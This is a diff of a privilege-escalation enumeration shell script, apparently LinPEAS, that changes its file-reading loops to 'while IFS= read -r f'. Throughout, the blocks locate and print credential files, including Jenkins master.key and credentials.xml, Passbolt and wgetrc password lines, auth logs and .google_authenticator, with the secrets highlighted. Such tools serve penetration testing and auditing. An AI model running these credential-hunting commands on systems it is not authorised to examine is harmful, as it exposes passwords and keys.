-    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"settings$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "settings$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "^[[:space:]]*(authentication|authorization|xmlrpc_(port|host|protocol|listen|enabled|ssl_enabled)|client_use_https)[[:space:]]*:|^[[:space:]]*module[[:space:]]*:[[:space:]]*auth(n|z)_[[:alnum:]_]+" | head -n 30; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"settings\.yaml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings.yaml"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "settings\.yaml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings\.yaml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "^[[:space:]]*(authentication|authorization|xmlrpc_(port|host|protocol|listen|enabled|ssl_enabled)|client_use_https)[[:space:]]*:|^[[:space:]]*module[[:space:]]*:[[:space:]]*auth(n|z)_[[:alnum:]_]+" | head -n 30; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"users\.digest$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "users.digest"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "users\.digest$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,users\.digest$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"users\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "users.conf"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "users\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,users\.conf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"modules\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "modules.conf"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "modules\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,modules\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "^[[:space:]]*(\\[(authentication|authorization)\\]|module[[:space:]]*=[[:space:]]*auth(n|z)_[[:alnum:]_]+)" | head -n 20; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"settings$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "settings$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "^[[:space:]]*(authentication|authorization|xmlrpc_(port|host|protocol|listen|enabled|ssl_enabled)|client_use_https)[[:space:]]*:|^[[:space:]]*module[[:space:]]*:[[:space:]]*auth(n|z)_[[:alnum:]_]+" | head -n 30; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"settings\.yaml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "settings.yaml"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "settings\.yaml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,settings\.yaml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "^[[:space:]]*(authentication|authorization|xmlrpc_(port|host|protocol|listen|enabled|ssl_enabled)|client_use_https)[[:space:]]*:|^[[:space:]]*module[[:space:]]*:[[:space:]]*auth(n|z)_[[:alnum:]_]+" | head -n 30; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"users\.digest$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "users.digest"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "users\.digest$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,users\.digest$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"users\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "users.conf"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "users\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,users\.conf$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_PASSBOLT" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Passbolt Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_PASSBOLT\" | grep -E \"passbolt\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "passbolt.php"; fi; fi; printf "%s" "$PSTORAGE_PASSBOLT" | grep -E "passbolt\.php$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,passbolt\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "host|port|username|password|database" | grep -Ev "^#" | sed -${E} "s,[pP][aA][sS][sS].*|[uU][sS][eE][rR].*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_PASSBOLT\" | grep -E \"passbolt\.php$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "passbolt.php"; fi; fi; printf "%s" "$PSTORAGE_PASSBOLT" | grep -E "passbolt\.php$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,passbolt\.php$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "host|port|username|password|database" | grep -Ev "^#" | sed -${E} "s,[pP][aA][sS][sS].*|[uU][sS][eE][rR].*,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_JETTY" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Jetty Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_JETTY\" | grep -E \"jetty-realm\.properties$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "jetty-realm.properties"; fi; fi; printf "%s" "$PSTORAGE_JETTY" | grep -E "jetty-realm\.properties$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,jetty-realm\.properties$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_JETTY\" | grep -E \"jetty-realm\.properties$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "jetty-realm.properties"; fi; fi; printf "%s" "$PSTORAGE_JETTY" | grep -E "jetty-realm\.properties$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,jetty-realm\.properties$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_OPENMEDIAVAULT_CONFIGURATION_CANDIDATE" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing OpenMediaVault configuration candidate Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_OPENMEDIAVAULT_CONFIGURATION_CANDIDATE\" | grep -E \"config\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.xml"; fi; fi; printf "%s" "$PSTORAGE_OPENMEDIAVAULT_CONFIGURATION_CANDIDATE" | grep -E "config\.xml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.xml$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_OPENMEDIAVAULT_CONFIGURATION_CANDIDATE\" | grep -E \"config\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.xml"; fi; fi; printf "%s" "$PSTORAGE_OPENMEDIAVAULT_CONFIGURATION_CANDIDATE" | grep -E "config\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.xml$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Monit configuration candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES\" | grep -E \"\.monitrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".monitrc"; fi; fi; printf "%s" "$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES" | grep -E "\.monitrc$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.monitrc$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES\" | grep -E \"monitrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "monitrc"; fi; fi; printf "%s" "$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES" | grep -E "monitrc$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,monitrc$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES\" | grep -E \"\.monitrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".monitrc"; fi; fi; printf "%s" "$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES" | grep -E "\.monitrc$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.monitrc$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES\" | grep -E \"monitrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "monitrc"; fi; fi; printf "%s" "$PSTORAGE_MONIT_CONFIGURATION_CANDIDATES" | grep -E "monitrc$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,monitrc$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_TEAMCITY_DATA_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing TeamCity data candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_TEAMCITY_DATA_CANDIDATES\" | grep -E \"buildserver\.script$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "buildserver.script"; fi; fi; printf "%s" "$PSTORAGE_TEAMCITY_DATA_CANDIDATES" | grep -E "buildserver\.script$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,buildserver\.script$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_TEAMCITY_DATA_CANDIDATES\" | grep -E \"buildserver\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "buildserver.log"; fi; fi; printf "%s" "$PSTORAGE_TEAMCITY_DATA_CANDIDATES" | grep -E "buildserver\.log$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,buildserver\.log$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_TEAMCITY_DATA_CANDIDATES\" | grep -E \"TeamCity_Backup_.*\.zip$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "TeamCity_Backup_*.zip"; fi; fi; printf "%s" "$PSTORAGE_TEAMCITY_DATA_CANDIDATES" | grep -E "TeamCity_Backup_.*\.zip$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,TeamCity_Backup_.*\.zip$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_TEAMCITY_DATA_CANDIDATES\" | grep -E \"buildserver\.script$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "buildserver.script"; fi; fi; printf "%s" "$PSTORAGE_TEAMCITY_DATA_CANDIDATES" | grep -E "buildserver\.script$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,buildserver\.script$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_TEAMCITY_DATA_CANDIDATES\" | grep -E \"buildserver\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "buildserver.log"; fi; fi; printf "%s" "$PSTORAGE_TEAMCITY_DATA_CANDIDATES" | grep -E "buildserver\.log$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,buildserver\.log$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_TEAMCITY_DATA_CANDIDATES\" | grep -E \"TeamCity_Backup_.*\.zip$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "TeamCity_Backup_*.zip"; fi; fi; printf "%s" "$PSTORAGE_TEAMCITY_DATA_CANDIDATES" | grep -E "TeamCity_Backup_.*\.zip$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,TeamCity_Backup_.*\.zip$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_JENKINS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Jenkins Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"master\.key$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "master.key"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "master\.key$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,master\.key$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"hudson\.util\.Secret$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "hudson.util.Secret"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "hudson\.util\.Secret$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,hudson\.util\.Secret$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"credentials\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "credentials.xml"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "credentials\.xml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,credentials\.xml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,secret.*|password.*|token.*|SecretKey.*|credentialId.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"config\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.xml"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "config\.xml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.xml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "secret.*|password.*|token.*|SecretKey.*|credentialId.*" | sed -${E} "s,secret.*|password.*|token.*|SecretKey.*|credentialId.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"jenkins$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*jenkins"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "jenkins$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,jenkins$,${SED_RED},"; find "$f" -name "build.xml" | while read ff; do ls -ld "$ff" | sed -${E} "s,build.xml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "secret.*|password.*" | sed -${E} "s,secret.*|password.*,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"master\.key$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "master.key"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "master\.key$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,master\.key$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"hudson\.util\.Secret$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "hudson.util.Secret"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "hudson\.util\.Secret$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,hudson\.util\.Secret$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"credentials\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "credentials.xml"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "credentials\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,credentials\.xml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,secret.*|password.*|token.*|SecretKey.*|credentialId.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"config\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "config.xml"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "config\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,config\.xml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "secret.*|password.*|token.*|SecretKey.*|credentialId.*" | sed -${E} "s,secret.*|password.*|token.*|SecretKey.*|credentialId.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_JENKINS\" | grep -E \"jenkins$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*jenkins"; fi; fi; printf "%s" "$PSTORAGE_JENKINS" | grep -E "jenkins$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,jenkins$,${SED_RED},"; find "$f" -name "build.xml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,build.xml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "secret.*|password.*" | sed -${E} "s,secret.*|password.*,${SED_RED},g"; done; echo "";done; echo "";
 fi
 
 
 if [ "$PSTORAGE_WGET" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Wget Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_WGET\" | grep -E \"\.wgetrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".wgetrc"; fi; fi; printf "%s" "$PSTORAGE_WGET" | grep -E "\.wgetrc$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.wgetrc$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,[pP][aA][sS][sS].*|[uU][sS][eE][rR].*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WGET\" | grep -E \"\.wgetrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".wgetrc"; fi; fi; printf "%s" "$PSTORAGE_WGET" | grep -E "\.wgetrc$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.wgetrc$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,[pP][aA][sS][sS].*|[uU][sS][eE][rR].*,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_AXEL_DOWNLOAD_CONFIGURATION_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Axel download configuration candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_AXEL_DOWNLOAD_CONFIGURATION_CANDIDATES\" | grep -E \"\.axelrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".axelrc"; fi; fi; printf "%s" "$PSTORAGE_AXEL_DOWNLOAD_CONFIGURATION_CANDIDATES" | grep -E "\.axelrc$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.axelrc$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_AXEL_DOWNLOAD_CONFIGURATION_CANDIDATES\" | grep -E \"\.axelrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".axelrc"; fi; fi; printf "%s" "$PSTORAGE_AXEL_DOWNLOAD_CONFIGURATION_CANDIDATES" | grep -E "\.axelrc$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.axelrc$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_INTERESTING_LOGS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Interesting logs Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_INTERESTING_LOGS\" | grep -E \"access\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "access.log"; fi; fi; printf "%s" "$PSTORAGE_INTERESTING_LOGS" | grep -E "access\.log$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,access\.log$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_INTERESTING_LOGS\" | grep -E \"error\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "error.log"; fi; fi; printf "%s" "$PSTORAGE_INTERESTING_LOGS" | grep -E "error\.log$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,error\.log$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_INTERESTING_LOGS\" | grep -E \"auth\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "auth.log"; fi; fi; printf "%s" "$PSTORAGE_INTERESTING_LOGS" | grep -E "auth\.log$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,auth\.log$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_INTERESTING_LOGS\" | grep -E \"access\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "access.log"; fi; fi; printf "%s" "$PSTORAGE_INTERESTING_LOGS" | grep -E "access\.log$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,access\.log$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_INTERESTING_LOGS\" | grep -E \"error\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "error.log"; fi; fi; printf "%s" "$PSTORAGE_INTERESTING_LOGS" | grep -E "error\.log$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,error\.log$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_INTERESTING_LOGS\" | grep -E \"auth\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "auth.log"; fi; fi; printf "%s" "$PSTORAGE_INTERESTING_LOGS" | grep -E "auth\.log$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,auth\.log$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_CRASH_REPORT_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Crash report candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_CRASH_REPORT_CANDIDATES\" | grep -E \"\.crash$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*.crash"; fi; fi; printf "%s" "$PSTORAGE_CRASH_REPORT_CANDIDATES" | grep -E "\.crash$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.crash$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_CRASH_REPORT_CANDIDATES\" | grep -E \"\.crash$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*.crash"; fi; fi; printf "%s" "$PSTORAGE_CRASH_REPORT_CANDIDATES" | grep -E "\.crash$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.crash$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_JUPYTER_STARTUP_LOG_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Jupyter startup log candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_JUPYTER_STARTUP_LOG_CANDIDATES\" | grep -E \"jupyter-.*\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "jupyter-*.log"; fi; fi; printf "%s" "$PSTORAGE_JUPYTER_STARTUP_LOG_CANDIDATES" | grep -E "jupyter-.*\.log$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,jupyter-.*\.log$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_JUPYTER_STARTUP_LOG_CANDIDATES\" | grep -E \"jupyter-.*\.log$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "jupyter-*.log"; fi; fi; printf "%s" "$PSTORAGE_JUPYTER_STARTUP_LOG_CANDIDATES" | grep -E "jupyter-.*\.log$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,jupyter-.*\.log$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_SURICATA_EVENT_LOG_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Suricata event log candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_SURICATA_EVENT_LOG_CANDIDATES\" | grep -E \"eve.*\.json.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "eve*.json*"; fi; fi; printf "%s" "$PSTORAGE_SURICATA_EVENT_LOG_CANDIDATES" | grep -E "eve.*\.json.*$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,eve.*\.json.*$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SURICATA_EVENT_LOG_CANDIDATES\" | grep -E \"eve.*\.json.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "eve*.json*"; fi; fi; printf "%s" "$PSTORAGE_SURICATA_EVENT_LOG_CANDIDATES" | grep -E "eve.*\.json.*$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,eve.*\.json.*$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_OTHER_INTERESTING" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Other Interesting Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"\.npmrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".npmrc"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "\.npmrc$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.npmrc$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"printers\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "printers.conf"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "printers\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,printers\.conf$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"\.bashrc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".bashrc"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "\.bashrc$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.bashrc$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"\.google_authenticator$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".google_authenticator"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "\.google_authenticator$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.google_authenticator$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"hosts\.equiv$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "hosts.equiv"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "hosts\.equiv$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,hosts\.equiv$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"\.lesshst$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".lesshst"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "\.lesshst$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.lesshst$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"\.plan$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".plan"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "\.plan$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.plan$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"\.profile$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".profile"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "\.profile$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.profile$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_OTHER_INTERESTING\" | grep -E \"\.recently-used\.xbel$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".recently-used.xbel"; fi; fi; printf "%s" "$PSTORAGE_OTHER_INTERESTING" | grep -E "\.recently-used\.xbel$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.recently-used\.xbel$,${SED_RED},"; done; echo "";
